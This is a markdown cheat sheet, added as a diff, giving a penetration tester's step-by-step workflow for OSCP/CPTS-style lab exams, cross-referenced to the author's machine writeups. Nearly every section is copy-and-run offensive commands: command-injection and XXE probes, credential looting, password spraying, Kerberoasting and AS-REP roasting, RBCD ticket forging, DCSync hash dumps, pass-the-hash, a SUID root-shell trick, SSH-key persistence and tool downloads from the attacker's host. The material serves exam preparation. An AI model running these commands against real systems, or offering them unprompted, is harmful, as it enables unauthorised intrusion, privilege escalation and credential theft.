@@ -1,0 +1,533 @@
+---
+title: "Cheatsheets"
+description: "My pentest flow from recon to root, plus Active Directory, built from my own writeups. For OSCP / CPTS-style exams."
+order: 2
+---
+
+> **How to use this.** Work top to bottom, the way you'd work a box. Each step starts with the questions to ask yourself; the commands answer them. *Seen in* links go to the writeup where I actually used it. Set the variables once (below) and every command copies and runs as-is.
+
+## Map
+
+- **[Set up](#set-up)** · variables, `/etc/hosts`
+- **[1 · Recon](#recon)** · what is open?
+- **[2 · Enumeration](#enumeration)** · what is each service hiding?
+  - [Web](#web) · [SMB](#smb) · [NFS](#nfs) · [LDAP](#ldap) · [Databases](#databases) · [Other ports](#other-ports)
+- **[3 · Vulns and CVEs](#vulns-and-cves)** · is there a known bug for this version?
+- **[4 · Foothold](#foothold)** · catch a shell, make it usable, move files
+- **[5 · Lateral movement](#lateral-movement)** · loot creds, reuse them, reach internal services
+- **[6 · Privesc: Linux](#privesc-linux)** · **[Privesc: Windows](#privesc-windows)**
+- **[7 · Active Directory](#active-directory)** · a domain is its own path
+  - [No credentials](#ad-no-credentials) · [One user](#ad-one-user) · [BloodHound and ACLs](#ad-bloodhound-and-acls) · [RBCD](#ad-rbcd) · [Dump and move](#ad-dump-and-move) · [Gotchas](#ad-gotchas)
+- **[When stuck](#when-stuck)**
+
+## Set up
+
+```bash
+export IP=10.129.x.x        # target
+export LHOST=10.10.x.x      # your VPN IP: ip a show tun0
+export DOMAIN=box.htb       # from nmap / the redirect
+echo "$IP $DOMAIN" | sudo tee -a /etc/hosts
+```
+
+- `tee -a` appends to the file; `sudo` because `/etc/hosts` belongs to root.
+- Add every new vhost you find to the same line: `echo "$IP staging.$DOMAIN" | sudo tee -a /etc/hosts`.
+
+## Recon
+
+**Ask:** Is the host up? Which TCP ports are open, and what versions? Did I scan *all* 65535 ports? Anything on UDP?
+
+```bash
+nmap -sC -sV -oA initial $IP
+nmap -p- --min-rate 1000 -oA allports $IP
+nmap -sC -sV -p 22,80,8080 -oA targeted $IP
+sudo nmap -sU --top-ports 50 $IP
+```
+
+- `-sC` default scripts (titles, banners, certs) · `-sV` version detection · `-oA <name>` save normal/grep/XML output.
+- `-p-` all 65535 ports · `--min-rate 1000` send at least 1000 packets/s so it finishes.
+- `-p 22,80,8080` re-run scripts only on the ports the full scan found.
+- `-sU` UDP (needs root, slow) · `--top-ports 50` only the most common.
+- `-Pn` skip the ping check when nmap says *"Host seems down"*.
+
+*Seen in:* [Layover](/writeups/machines/layover/) (needed `-Pn` and `-p-`), [Stream](/writeups/machines/stream/) (the service I needed only showed up on a full re-scan).
+
+## Enumeration
+
+### Web
+
+**Ask:** Does it redirect to a hostname (add it to hosts)? What is the stack and **exact version** (footer, About page, headers, `/api/version`)? Hidden directories? Other vhosts? What do the JS files reveal? Is my input reflected (SSTI), fetched (SSRF), parsed as XML (XXE), or sent to a shell?
+
+```bash
+whatweb http://$DOMAIN
+curl -sI http://$DOMAIN
+```
+
+- `whatweb` fingerprints frameworks and versions · `curl -s` silent, `-I` headers only (look at `Server`, `X-Powered-By`).
+
+**Directories**
+
+```bash
+ffuf -u http://$DOMAIN/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt -fs 1234
+gobuster dir -u http://$DOMAIN -w /usr/share/wordlists/dirb/common.txt -x php,txt
+```
+
+- `FUZZ` marks where each word goes · `-w` wordlist.
+- `-fs 1234` hide responses of that size (the "not found" page that still returns 200) · `-fc 302` hide a status code · `-mc all` show every code.
+- `-k` ignore a self-signed TLS certificate · gobuster `-x php,txt` also try those extensions.
+- Run once without filters, note the size of the junk response, then filter it.
+
+*Seen in:* [Cohort](/writeups/machines/cohort/) (`-k -fs 908`), [Touch](/writeups/machines/touch/) (`-fc 302`), [Stream](/writeups/machines/stream/) (found `/actuator`), [Orion](/writeups/machines/orion/), [Connected](/writeups/machines/connected/).
+
+**Virtual hosts**
+
+```bash
+ffuf -u http://$DOMAIN -H "Host: FUZZ.$DOMAIN" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -fs 178
+```
+
+- `-H "Host: FUZZ.$DOMAIN"` keeps the IP and swaps the Host header, so the server picks a different site.
+- `-fs` = size of the default page (learn it from the first run).
+
+*Seen in:* [Silentium](/writeups/machines/silentium/) (`staging`), [Helix](/writeups/machines/helix/) (`flow`), [Nexus](/writeups/machines/nexus/) (`git`, `billing`).
+
+**Quick wins to check**
+
+- **Exposed `.git`** → read the history for secrets that were "removed". [Nexus](/writeups/machines/nexus/)
+- **Spring Boot `/actuator`** → `/actuator/heapdump`, then `strings -n 6 heapdump | grep -i pass`. [Stream](/writeups/machines/stream/)
+- **Version endpoints** like `/api/version`. [Cohort](/writeups/machines/cohort/)
+- **JS bundles** leak API routes and how auth is checked. [TwoMillion](/writeups/machines/twomillion/), [Principal](/writeups/machines/principal/)
+- **JWT cookies** → decode at jwt.io; check the claims and the algorithm. [DutyBound](/writeups/machines/dutybound/), [Principal](/writeups/machines/principal/)
+
+**Input probes**
+
+| Behaviour | First probe | Seen in |
+| --- | --- | --- |
+| Input rendered back | polyglot `${{<%[%'"}}%\.`, then `{{7*7}}` / `${7*7}` to identify the template engine | [TakeOff](/writeups/machines/takeoff/), [JinjaCare](/writeups/challenges/web/jinjacare/), [Spookifier](/writeups/challenges/web/spookifier/) |
+| Database errors | a single `'`; then `sqlmap -r req.txt --batch` | [Connected](/writeups/machines/connected/) |
+| XML accepted | a `<!DOCTYPE>` with an external entity pointing at `file:///etc/passwd` | [Stream](/writeups/machines/stream/) |
+| Server fetches a URL you give | `http://127.0.0.1:<port>/`; if blocked try `127.1` or `0x7f000001` | [Cohort](/writeups/machines/cohort/) |
+| Field ends up in a shell command | `;id`, `$(id)`, `` `id` `` | [TwoMillion](/writeups/machines/twomillion/), [Enigma](/writeups/machines/enigma/) |
+
+- `sqlmap -r req.txt` replays a request saved from Burp (right-click → Copy to file) · `--batch` accepts default answers.
+
+### SMB
+
+**Ask:** Null or guest session? Which shares can I read? Any files with credentials (scripts, configs, binaries)? Can I list users?
+
+```bash
+nxc smb $IP -u '' -p '' --shares
+nxc smb $IP -u 'guest' -p '' --shares
+smbclient -N -L //$IP
+smbclient -N //$IP/share
+```
+
+- `nxc` = NetExec · `-u '' -p ''` null session · `--shares` lists shares *with your access level*.
+- `smbclient -N` no password · `-L` list shares · inside a share: `recurse ON`, `prompt OFF`, `mget *` downloads everything.
+- A share that isn't a Windows default (`ADMIN$`, `C$`, `IPC$`, `NETLOGON`, `SYSVOL`) is the first thing to read.
+
+*Seen in:* [Support](/writeups/machines/support/) (the `support-tools` share held `UserInfo.exe` with an LDAP password inside).
+
+### NFS
+
+```bash
+showmount -e $IP
+sudo mkdir -p /mnt/nfs && sudo mount -t nfs $IP:/srv/share /mnt/nfs -o vers=3,nolock
+```
+
+- `showmount -e` lists exports and who may mount them (`*` = anyone).
+- `vers=3,nolock` avoids the most common mount errors.
+- Look for documents with credentials; `no_root_squash` in the export can also mean root on the box.
+
+*Seen in:* [Enigma](/writeups/machines/enigma/) (an onboarding PDF with webmail creds).
+
+### LDAP
+
+```bash
+ldapsearch -x -H ldap://$IP -s base namingcontexts
+ldapsearch -x -H ldap://$IP -D "user@$DOMAIN" -w 'PASS' -b "DC=box,DC=htb" "(objectClass=user)" sAMAccountName description info
+```
+
+- `-x` simple auth · `-H` server · `-s base namingcontexts` asks for the domain's base DN without logging in.
+- `-D` who to bind as · `-w` password · `-b` where to search · the filter and attribute names come last.
+- Read `description` and `info`: admins leave passwords there.
+
+*Seen in:* [Support](/writeups/machines/support/) (password in the `info` attribute).
+
+### Databases
+
+```bash
+mysql -h 127.0.0.1 -u root -p'PASS' dbname -e 'show tables;'
+sqlite3 app.db .dump
+impacket-mssqlclient "$DOMAIN/user:PASS@$IP" -windows-auth
+```
+
+- `mysql -p'PASS'` no space after `-p` · `-e` run one query and exit.
+- `sqlite3 file .dump` prints the whole database as SQL.
+- `mssqlclient -windows-auth` uses a domain/Windows account; inside it: `enum_impersonate`, `exec_as_login <user>`, `enable_xp_cmdshell`, `xp_cmdshell whoami`.
+
+*Seen in:* [Orion](/writeups/machines/orion/), [Enigma](/writeups/machines/enigma/) (MySQL user table), [Reactor](/writeups/machines/reactor/) (SQLite), [Unclaimed](/writeups/machines/unclaimed/) (MSSQL impersonation → `xp_cmdshell`), [Touch](/writeups/machines/touch/) (MySQL root running as SYSTEM).
+
+### Other ports
+
+| Port | Service | First move |
+| --- | --- | --- |
+| 21 | FTP | `ftp $IP` as `anonymous` with an empty password |
+| 22 | SSH | usually needs creds; check the version for auth bypasses ([DoubleTake](/writeups/machines/doubletake/)) |
+| 23 | Telnet | check the version ([Orion](/writeups/machines/orion/), local-only there) |
+| 161/udp | SNMP | `snmpwalk -v2c -c public $IP` (`-c` community string) |
+| 3389 | RDP | `xfreerdp /v:$IP /u:user /p:'PASS' /cert:ignore /dynamic-resolution` ([Layover](/writeups/machines/layover/), [Touch](/writeups/machines/touch/)) |
+| 5985 | WinRM | `evil-winrm -i $IP -u user -p 'PASS'` once you have creds |
+| 9100 | Printer (PJL) | filesystem commands can read and write files ([Paperwork](/writeups/machines/paperwork/)) |
+
+## Vulns and CVEs
+
+**Ask:** What is the exact product and version? Is there a public exploit? Does it need authentication? Have I *read* the PoC before running it?
+
+```bash
+searchsploit freepbx
+searchsploit -x php/webapps/52031.php
+searchsploit -m php/webapps/52031.php
+```
+
+- `-x` read an exploit in the terminal · `-m` copy it into the current folder.
+- Also search the web for `<product> <version> CVE` and check GitHub Security Advisories.
+- If a PoC needs auth you don't have, look for a different bug or a way to get an account (password reset, registration).
+
+**Where the version came from in my writeups**
+
+| Source | Seen in |
+| --- | --- |
+| Page footer | [Layover](/writeups/machines/layover/) (Craft CMS 5.9.8) |
+| About / Help dialog | [Enigma](/writeups/machines/enigma/), [Helix](/writeups/machines/helix/) (NiFi 1.21.0) |
+| `/api/version` | [Cohort](/writeups/machines/cohort/) (marimo 0.20.4) |
+| Response headers / page source | [Reactor](/writeups/machines/reactor/) (Next.js 15.0.3) |
+| `searchsploit` | [Connected](/writeups/machines/connected/) (FreePBX) |
+| `dpkg -l` on the box | [Cohort](/writeups/machines/cohort/) (a held-back PackageKit) |
+
+## Foothold
+
+**Listener**
+
+```bash
+rlwrap nc -lvnp 4444
+```
+
+- `-l` listen · `-v` verbose · `-n` no DNS lookups · `-p` port · `rlwrap` gives you arrow keys and history.
+- For the reverse-shell one-liner itself, use a generator such as revshells.com and pick the language the target has.
+
+**Make the shell usable**
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# press Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm
+```
+
+- `pty.spawn` gives a real terminal · `stty raw -echo` passes keys like Ctrl+C and Tab to the remote shell · `fg` brings it back.
+
+*Seen in:* [Silentium](/writeups/machines/silentium/), and my FireFlow notes (not published yet).
+
+**A more stable way in: plant an SSH key**
+
+```bash
+ssh-keygen -t ed25519 -f ./key -N ''
+# on the target, as the user you want:
+mkdir -p ~/.ssh && echo '<contents of key.pub>' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys
+ssh -i ./key user@$IP
+```
+
+- `-t ed25519` key type · `-f` file name · `-N ''` no passphrase.
+
+*Seen in:* [TakeOff](/writeups/machines/takeoff/), [Paperwork](/writeups/machines/paperwork/), [DevHub](/writeups/machines/devhub/).
+
+**Moving files**
+
+```bash
+python3 -m http.server 8000                                 # on Kali, in the folder with the file
+wget http://$LHOST:8000/linpeas.sh -O /tmp/linpeas.sh        # Linux target
+curl http://$LHOST:8000/linpeas.sh -o /tmp/linpeas.sh        # Linux target, no wget
+iwr http://$LHOST:8000/winPEASx64.exe -OutFile C:\Windows\Temp\wp.exe   # Windows PowerShell
+impacket-smbserver share . -smb2support                      # on Kali, then on Windows: copy \\LHOST\share\file .
+scp ./file user@$IP:/tmp/                                    # when you have SSH
+```
+
+- `-O` / `-o` output file · `iwr` = `Invoke-WebRequest` · `-smb2support` makes the share work with modern Windows.
+
+*Seen in:* [Connected](/writeups/machines/connected/) (linpeas over HTTP), [TwoMillion](/writeups/machines/twomillion/) (`scp` of a PoC), [Unclaimed](/writeups/machines/unclaimed/) (`iwr`).
+
+## Lateral movement
+
+**Ask:** What credentials live on this box? Who are the real users? Does any password I've found work somewhere else (another user, SSH, the database, the web app)? What is listening only on localhost?
+
+**Loot credentials**
+
+```bash
+find / \( -name ".env" -o -name "*.conf" -o -name "config*.php" -o -name "*.kdbx" \) 2>/dev/null | grep -v '^/proc'
+grep -rniE "pass(word)?|secret|token" /var/www /opt /etc 2>/dev/null | head -50
+env
+cat ~/.bash_history
+grep -E 'sh$' /etc/passwd
+```
+
+- `\( … -o … \)` match any of the names · `2>/dev/null` hide permission errors.
+- `grep -rniE` recursive, show line numbers, case-insensitive, extended regex.
+- `env` shows environment variables (apps love putting passwords there).
+- Users with a real shell (`sh$`) are the accounts worth targeting.
+
+*Seen in:* [Orion](/writeups/machines/orion/), [Nexus](/writeups/machines/nexus/), [TwoMillion](/writeups/machines/twomillion/) (`.env`), [Silentium](/writeups/machines/silentium/) (`env`), [DoubleTake](/writeups/machines/doubletake/) (Firefox `logins.json`).
+
+**Crack hashes**
+
+```bash
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt
+keepass2john vault.kdbx > hash.txt
+```
+
+- `-m` hash type, then the hash file and the wordlist. `hashcat --identify hash.txt` suggests the mode.
+
+| Mode | Hash | Seen in |
+| --- | --- | --- |
+| 0 | MD5 | [Reactor](/writeups/machines/reactor/) (CrackStation was enough) |
+| 1000 | NTLM | — |
+| 3200 | bcrypt `$2*$` | [Enigma](/writeups/machines/enigma/) |
+| 5600 | NetNTLMv2 (Responder) | [Noxious](/writeups/sherlocks/noxious/) |
+| 13100 | Kerberoast TGS | [Campfire-1](/writeups/sherlocks/campfire-1/) (defender side) |
+| 18200 | AS-REP roast | [Campfire-2](/writeups/sherlocks/campfire-2/) (defender side) |
+| 13400 | KeePass | [Obscure](/writeups/challenges/forensics/obscure/) |
+| 10700 | PDF | [Helix](/writeups/machines/helix/) (guessing beat cracking) |
+
+**Try every password everywhere**
+
+```bash
+nxc ssh $IP -u users.txt -p passwords.txt --continue-on-success
+nxc smb $IP -u users.txt -p passwords.txt --continue-on-success
+```
+
+- `-u` / `-p` take a single value *or* a file · `--continue-on-success` keeps going after the first hit.
+
+*Seen in:* [Enigma](/writeups/machines/enigma/), [TwoMillion](/writeups/machines/twomillion/), [Silentium](/writeups/machines/silentium/), [DoubleTake](/writeups/machines/doubletake/) (all password reuse).
+
+**Reach internal services (port forwarding)**
+
+```bash
+ss -tulnp
+ssh -L 8080:127.0.0.1:8080 user@$IP
+ssh -L 8081:127.0.0.1:8081 -L 4840:127.0.0.1:4840 user@$IP
+```
+
+- `ss -tulnp` TCP + UDP, listening, numeric, with the owning process. Anything on `127.0.0.1` is a lead.
+- `-L <local port>:<host as seen from the target>:<port>` then browse `http://127.0.0.1:8080` on Kali. Repeat `-L` for more ports.
+- No SSH? `chisel`: on Kali `chisel server -p 9001 --reverse`, on the target `chisel client $LHOST:9001 R:8080:127.0.0.1:8080`. For whole subnets (CPTS pivoting), look at ligolo-ng.
+
+*Seen in:* [Silentium](/writeups/machines/silentium/) (Gogs on 3001), [DevHub](/writeups/machines/devhub/) (Jupyter, internal API), [Helix](/writeups/machines/helix/) (OPC UA).
+
+## Privesc: Linux
+
+**Ask, in this order:** Can I `sudo` anything? What groups am I in, and what do they own? SUID binaries or capabilities? What runs as root (processes, timers, cron) and can I influence it? What listens only on localhost? Are the kernel and packages old? Am I in a container or the `docker` group?
+
+```bash
+sudo -l
+id
+find / -group "$(id -gn)" -not -path '/proc/*' 2>/dev/null
+find / -perm -4000 -type f 2>/dev/null
+getcap -r / 2>/dev/null
+ps -ef --forest | less -S
+systemctl list-timers --all
+cat /etc/crontab; ls -la /etc/cron.*
+ss -tulnp
+uname -a; cat /etc/os-release
+dpkg -l | grep '^hi'
+```
+
+- `sudo -l` what you may run as root → look it up on GTFOBins.
+- `find -group "$(id -gn)"` files your group owns (swap in any group from `id`).
+- `-perm -4000` SUID files · `getcap -r /` binaries with capabilities.
+- `ps -ef --forest` every process as a tree; `less -S` stops long lines wrapping. Look for root processes and odd flags.
+- `list-timers --all` scheduled systemd jobs; a custom timer is a strong lead.
+- `dpkg -l | grep '^hi'` packages pinned so they never update.
+- Automate it too: `linpeas.sh` (everything) and `pspy64` (watch processes start, catches cron jobs).
+
+| You found | Then | Seen in |
+| --- | --- | --- |
+| A `sudo` entry | GTFOBins for that binary | — |
+| Your group owns a file a root service reads | edit that file | [DutyBound](/writeups/machines/dutybound/), [Principal](/writeups/machines/principal/) |
+| A root timer or service running a script | change what it runs or reads | [Nexus](/writeups/machines/nexus/), [Stream](/writeups/machines/stream/), [Connected](/writeups/machines/connected/) |
+| A root service on localhost | forward it and attack it | [Reactor](/writeups/machines/reactor/), [Orion](/writeups/machines/orion/), [Silentium](/writeups/machines/silentium/), [DevHub](/writeups/machines/devhub/) |
+| An old kernel or held package | look up its CVE | [TwoMillion](/writeups/machines/twomillion/), [Cohort](/writeups/machines/cohort/) |
+| `docker` group or a container with host mounts | write into the host through the mount | [TakeOff](/writeups/machines/takeoff/), [DoubleTake](/writeups/machines/doubletake/) |
+
+**Once something runs your command as root**
+
+```bash
+cp /bin/bash /tmp/rootbash; chmod u+s /tmp/rootbash
+/tmp/rootbash -p
+```
+
+- `chmod u+s` sets SUID so the copy runs as its owner (root) · `-p` tells bash to keep those privileges.
+
+*Seen in:* [DutyBound](/writeups/machines/dutybound/), [Reactor](/writeups/machines/reactor/), [TakeOff](/writeups/machines/takeoff/).
+
+## Privesc: Windows
+
+**Ask:** What privileges and groups do I have? Are credentials stored anywhere? Can I modify a service or scheduled task? What does winPEAS flag?
+
+```powershell
+whoami /priv
+whoami /groups
+net user
+net localgroup administrators
+cmdkey /list
+.\winPEASx64.exe
+```
+
+- `whoami /priv` the single most useful command here (see the table) · `cmdkey /list` saved credentials.
+
+| Privilege | What it gives you | Seen in |
+| --- | --- | --- |
+| `SeImpersonatePrivilege` | SYSTEM with a "potato" tool (GodPotato, PrintSpoofer) | — |
+| `SeBackupPrivilege` | read any file: `robocopy /b <dir> C:\Windows\Temp <file>`, or `reg save hklm\sam` + `reg save hklm\system` | [Unclaimed](/writeups/machines/unclaimed/) |
+| `SeRestorePrivilege` | write any file | [Unclaimed](/writeups/machines/unclaimed/) |
+| `SeDebugPrivilege` | dump LSASS for credentials | — |
+
+```bash
+impacket-secretsdump -sam sam -system system LOCAL
+```
+
+- Offline: reads hashes out of the saved SAM and SYSTEM hives (`LOCAL` = from files, not over the network).
+
+## Active Directory
+
+> **My own coverage is thin here:** [Support](/writeups/machines/support/) is my only AD machine so far, and the [Campfire-1](/writeups/sherlocks/campfire-1/), [Campfire-2](/writeups/sherlocks/campfire-2/), [Noxious](/writeups/sherlocks/noxious/), [Reaper](/writeups/sherlocks/reaper/) and [CrownJewel-1](/writeups/sherlocks/crownjewel-1/) Sherlocks show the same attacks from the defender's side. Everything marked **(standard)** is the usual OSCP / CPTS workflow that I haven't used in a writeup yet.
+
+The path, as a tree:
+
+```text
+no creds ──► usernames ──► AS-REP roast / password spray ──► first user
+first user ──► shares, WinRM, Kerberoast, BloodHound
+BloodHound ──► ACL edges ──► another user / group / computer
+computer you control ──► RBCD ──► admin on that host
+DCSync rights or DA ──► dump every hash ──► pass-the-hash anywhere
+```
+
+```bash
+echo "$IP $DOMAIN dc.$DOMAIN" | sudo tee -a /etc/hosts
+export USER=someone PASS='Passw0rd!'
+```
+
+### AD: no credentials
+
+**Ask:** Null or guest access? Can I build a user list? Does any account skip Kerberos pre-auth? Am I on an internal network where Responder works?
+
+```bash
+nxc smb $IP -u '' -p '' --users
+nxc smb $IP -u 'guest' -p '' --rid-brute | grep SidTypeUser
+kerbrute userenum -d $DOMAIN --dc $IP /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+impacket-GetNPUsers "$DOMAIN/" -usersfile users.txt -no-pass -dc-ip $IP -format hashcat -outputfile asrep.txt
+nxc smb $IP -u users.txt -p 'Welcome2026!' --continue-on-success
+```
+
+- `--users` list users over SMB/RPC · `--rid-brute` walk SIDs to find accounts.
+- `kerbrute userenum` checks names against Kerberos without logging in.
+- `GetNPUsers` asks for AS-REPs of accounts without pre-auth · `-no-pass` you have no password · `-format hashcat` crack with mode 18200. **(standard)**
+- A spray is one password across all users; check the lockout policy first with `--pass-pol` once you have any account. **(standard)**
+- On an internal network, `sudo responder -I eth0` captures NetNTLMv2 hashes (mode 5600) from typo'd share names. See [Noxious](/writeups/sherlocks/noxious/).
+
+### AD: one user
+
+**Ask:** What can this user read? Can it log in with WinRM? Are there kerberoastable service accounts? What does BloodHound say?
+
+```bash
+nxc smb $IP -u $USER -p "$PASS" --shares
+nxc winrm $IP -u $USER -p "$PASS"
+evil-winrm -i $IP -u $USER -p "$PASS"
+impacket-GetUserSPNs "$DOMAIN/$USER:$PASS" -dc-ip $IP -request -outputfile kerberoast.txt
+bloodhound-ce-python -d $DOMAIN -u $USER -p "$PASS" -ns $IP -c All --zip
+```
+
+- `nxc winrm` prints `(Pwn3d!)` when the account may use WinRM → `evil-winrm` gives a shell.
+- `GetUserSPNs -request` gets tickets for service accounts → crack with mode 13100. **(standard)**
+- `bloodhound-ce-python` collects the domain graph · `-ns` DNS server (the DC) · `-c All` every collection method · `--zip` one file to upload.
+
+*Seen in:* [Support](/writeups/machines/support/) (WinRM as `support`, then BloodHound).
+
+### AD: BloodHound and ACLs
+
+```bash
+curl -L https://ghst.ly/getbhce -o docker-compose.yml
+sudo docker compose up -d
+sudo docker compose logs bloodhound | grep -i "initial password"
+```
+
+- Open `http://localhost:8080`, log in as `admin` with that password, upload the zip.
+- Workflow: search your user → **Mark as owned** → open **Outbound Object Control** → right-click an edge → **Windows/Linux Abuse** tells you the commands.
+
+| Edge on a target | What it lets you do |
+| --- | --- |
+| `ForceChangePassword` or `GenericAll` on a user | set their password |
+| `GenericAll` or `AddMember` on a group | add yourself to it |
+| `WriteDacl` on the domain | give yourself DCSync rights |
+| `GenericAll` or `GenericWrite` on a computer | RBCD, see [the next section](#ad-rbcd) |
+
+```bash
+bloodyAD --host $IP -d $DOMAIN -u $USER -p "$PASS" set password target_user 'NewPass123!'
+bloodyAD --host $IP -d $DOMAIN -u $USER -p "$PASS" add groupMember 'GROUP NAME' $USER
+bloodyAD --host $IP -d $DOMAIN -u $USER -p "$PASS" add dcsync $USER
+```
+
+- `--host` the DC · `-d` domain · `-u` / `-p` your account. The verb (`set password`, `add groupMember`, `add dcsync`) matches the edge you have. **(standard)**
+
+- Rights often come **through a group**: in [Support](/writeups/machines/support/), `support` was a member of a group with `GenericAll` on the DC.
+
+### AD: RBCD
+
+When you can write to a computer object (here the DC), make it trust a computer you control, then ask for a ticket as Administrator.
+
+```bash
+nxc ldap $IP -u $USER -p "$PASS" -M maq
+impacket-addcomputer "$DOMAIN/$USER:$PASS" -computer-name 'ATTACK$' -computer-pass 'AttackPass123!' -dc-ip $IP
+impacket-rbcd "$DOMAIN/$USER:$PASS" -delegate-from 'ATTACK$' -delegate-to 'DC$' -action write -dc-ip $IP
+impacket-getST "$DOMAIN/ATTACK\$:AttackPass123!" -spn "cifs/dc.$DOMAIN" -impersonate Administrator -dc-ip $IP
+export KRB5CCNAME="Administrator@cifs_dc.$DOMAIN@${DOMAIN^^}.ccache"
+impacket-wmiexec -k -no-pass "dc.$DOMAIN"
+```
+
+- `-M maq` how many computers a normal user may add (needs to be above 0).
+- `addcomputer` creates `ATTACK$` · `rbcd -action write` sets `msDS-AllowedToActOnBehalfOfOtherIdentity` on the DC to trust it.
+- `getST -impersonate Administrator -spn cifs/…` gets a service ticket *as* Administrator for file/admin access to the DC.
+- `KRB5CCNAME` tells impacket which ticket to use · `${DOMAIN^^}` uppercases the domain · `-k -no-pass` use Kerberos, no password.
+
+*Seen in:* [Support](/writeups/machines/support/) (the whole chain).
+
+### AD: dump and move
+
+```bash
+impacket-secretsdump "$DOMAIN/$USER:$PASS@$IP"
+impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+evil-winrm -i $IP -u Administrator -H <NT hash>
+impacket-psexec "$DOMAIN/Administrator@$IP" -hashes :<NT hash>
+nxc smb 10.10.10.0/24 -u Administrator -H <NT hash>
+certipy find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout
+```
+
+- `secretsdump` over the network = DCSync (needs the replication rights) · with `-ntds -system LOCAL` = offline from copied files. **(standard)**
+- `-H` / `-hashes :<NT>` pass-the-hash: the NT hash works like the password.
+- `nxc … -H` over a range shows every host where that hash is admin.
+- `certipy find -vulnerable` checks AD Certificate Services for misconfigured templates (ESC1 and friends). **(standard)**
+
+*Seen in:* [CrownJewel-1](/writeups/sherlocks/crownjewel-1/) (an attacker copying `ntds.dit` + `SYSTEM` via a shadow copy, from the defender side).
+
+### AD: gotchas
+
+- **Clock skew:** Kerberos fails if your clock is more than 5 minutes off the DC. `sudo ntpdate $IP` (or `faketime`) fixes `KRB_AP_ERR_SKEW`.
+- **Names, not IPs, with Kerberos:** `-k` needs the FQDN (`dc.box.htb`) in `/etc/hosts`.
+- **Quote passwords** with `!` or `$` in **single quotes**, otherwise the shell rewrites them ([Nexus](/writeups/machines/nexus/) taught me that). Machine accounts end in `$`: quote or escape them.
+- **`STATUS_LOGON_FAILURE` vs `STATUS_ACCOUNT_LOCKED_OUT`:** stop spraying the moment you see lockouts.
+
+## When stuck
+
+- Re-scan **all** TCP ports, then UDP. [Stream](/writeups/machines/stream/)
+- Fuzz **vhosts**, not just directories.
+- Re-read every config file and environment variable on the box.
+- Check what listens on **localhost**.
+- Look up the **version** of everything: web apps, services, kernel, packages, even SSH.
+- Try every password you have against every user and service.
